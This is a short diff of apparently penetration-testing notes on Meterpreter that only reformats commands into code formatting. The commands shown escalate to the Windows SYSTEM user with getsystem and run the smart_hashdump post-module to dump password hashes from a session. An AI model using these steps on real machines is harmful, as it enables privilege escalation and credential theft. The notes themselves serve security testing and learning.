@@ -12,18 +12,17 @@ escalate privileges
 -------------------
 On windows machines we can often use meterpreter to escalate privileges to the system user, just type getsystem
 
-getsystem
+`getsystem`
 
-Sweet.
 
 ctrl z
 
-use post/windows/gather/smart_hashdump
-set SESSION 1
+`use post/windows/gather/smart_hashdump`
 
-exploit
+`set SESSION 1`
 
-Sweet.
+`exploit`
+
 
 ## Extensions
 
